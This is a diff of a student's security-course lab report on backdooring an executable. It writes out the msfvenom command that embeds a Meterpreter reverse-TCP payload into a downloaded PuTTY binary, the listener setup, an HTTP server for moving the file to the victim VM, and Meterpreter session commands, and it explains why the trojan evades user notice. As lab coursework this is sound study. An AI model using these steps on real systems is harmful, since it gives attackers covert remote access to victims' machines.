@@ -178,6 +178,7 @@ run
 2. What defensive measures can organizations implement to block macro-based attacks?
 
 Disable macros from the internet by default via Group Policy, restrict execution to macros signed by a trusted certificate, filter macro enabled attachments at the email gateway, and run regular phishing-awareness training so users are less likely to enable content on an unexpected document.
+
 ---
  
 ## Task 2: Backdoor an Executable (25 pts)
@@ -190,18 +191,26 @@ Disable macros from the internet by default via Group Policy, restrict execution
  
 Identify the legitimate Windows program you will backdoor (e.g., PuTTY, WinSCP).
  
-<img width="" height="" alt="image" src="" />
->TODO: caption (legitimate exe downloaded, original version)
+I will be using PuTTY for this task, specifically the binary downloaded [here](https://the.earth.li/~sgtatham/putty/latest/w64/putty.exe)
  
+
 ### Backdoor the executable with msfvenom
  
 ```bash
-msfvenom -p windows/meterpreter/reverse_tcp LHOST=<ATTACK_VM_IP> LPORT=<PORT> \
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<ATTACK_VM_IP> LPORT=<PORT> \
   -x <PATH_TO_ORIGINAL_EXE> -k -f exe -o <BACKDOORED_EXE_NAME>.exe
 ```
-<img width="" height="" alt="image" src="" />
+<img width="473" height="163" alt="image" src="https://github.com/user-attachments/assets/b7f89876-849e-4c19-b1ba-6f0af985e194" />
+
 >TODO: caption (msfvenom commands used to embed the payload — required deliverable #1)
 >(`-x` specifies the legitimate template exe, `-k` keeps its original functionality intact by running the payload in a separate thread)
+
+```
+# flags to know
+-x - use the real putty.exe as the template
+-k - keeps the original execution untouched to not disturb operability
+-o - output the backdoored binary
+```
 
 **Video (required deliverable #1 — the Metasploit commands used to embed the payload):**
 <!-- paste video embed/link here -->
@@ -216,7 +225,14 @@ set LHOST <ATTACK_VM_IP>
 set LPORT <PORT>
 run
 ```
-<img width="" height="" alt="image" src="" />
+
+<img width="459" height="209" alt="image" src="https://github.com/user-attachments/assets/80ad9d99-8434-439a-bbf5-bcbfc0d0aa93" />
+
+### Transfer the backdoored exe to the windows VM
+
+```
+python3 -m http.server 8000
+```
 
 ### Execute the backdoored program and verify the session
  
@@ -225,7 +241,7 @@ sessions -l
 sessions -i <SESSION_ID>
 getuid
 ```
-<img width="" height="" alt="image" src="" />
+<img width="459" height="311" alt="image" src="https://github.com/user-attachments/assets/819087a3-acf8-46cc-b11a-fbe244b07ead" />
 >TODO: caption (Meterpreter session established when executing the backdoored program — required deliverable #2)
 
 **Video (required deliverable #2 — the Meterpreter session being established when executing the backdoored program):**
@@ -235,7 +251,7 @@ getuid
  
 Demonstrate the backdoored application still performs its normal function (e.g., PuTTY still connects to an SSH server).
  
-<img width="" height="" alt="image" src="" />
+<img width="422" height="409" alt="image" src="https://github.com/user-attachments/assets/2064e991-14df-4575-b09e-1829e5a86162" />
 >TODO: caption (original program still functions correctly — required deliverable #3)
 
 **Video (required deliverable #3 — the original program still functions correctly):**
@@ -243,7 +259,7 @@ Demonstrate the backdoored application still performs its normal function (e.g.,
  
 ### Explanation: How this technique achieves persistence and evasion
  
-`msfvenom`'s `-x` flag wraps the Meterpreter payload around a legitimate template executable, and `-k` ("keep") launches that payload on its own thread separate from the original program's main execution path. The result is a single file that, when run, does two things at once: it executes the real application exactly as the user expects (so nothing looks wrong to them), and it silently spawns a reverse connection back to the attacker's listener in the background. This is evasive because there's no separate suspicious file for the user to notice — no second icon, no new shortcut, no obviously different program — the malicious functionality rides inside software the user already trusts and intends to run. It's not "persistence" in the sense of surviving reboot on its own (that would require an additional mechanism like a scheduled task or registry Run key), but every time the user launches the trojanized app, the attacker gets a fresh opportunity for a callback, which is functionally similar to persistence as long as the user keeps using that program.
+`msfvenom`'s `-x` flag wraps the Meterpreter payload around a legitimate template executable, and `-k` ("keep") launches that payload on its own thread separate from the original program's main execution path. The result is a single file that, when run, does two things at once: it executes the real application exactly as the user expects, and it silently spawns a reverse connection back to the attacker's listener in the background. This is evasive because there's no separate suspicious file for the user to notice. The malicious functionality rides inside software the user already trusts and runs. It's not "persistence" in the sense of surviving reboot on its own (that would require an additional mechanism like a scheduled task or registry Run key), but every time the user launches the trojanized app, the attacker gets a fresh opportunity for a callback, which is functionally similar to persistence as long as the user keeps using that program.
  
 ### Kill session and restart listener
  
